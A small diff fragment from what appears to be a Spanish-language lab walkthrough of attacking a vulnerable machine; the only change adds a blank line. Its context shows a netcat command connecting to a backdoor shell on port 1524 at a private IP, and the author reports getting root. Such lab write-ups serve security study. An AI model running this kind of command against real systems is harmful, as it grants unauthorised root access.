@@ -491,5 +491,6 @@ ahora lo ma importante como tenemos el Puerto 1524 el cual se está ejecutando u
 hacemos lo siguiente
 nc 192.168.43.144 1524
 y tenemos root
+
 <img width="394" height="551" alt="image" src="https://github.com/user-attachments/assets/8bb9c4cf-12a8-4c8e-8819-9bb1049c2dbb" />
 
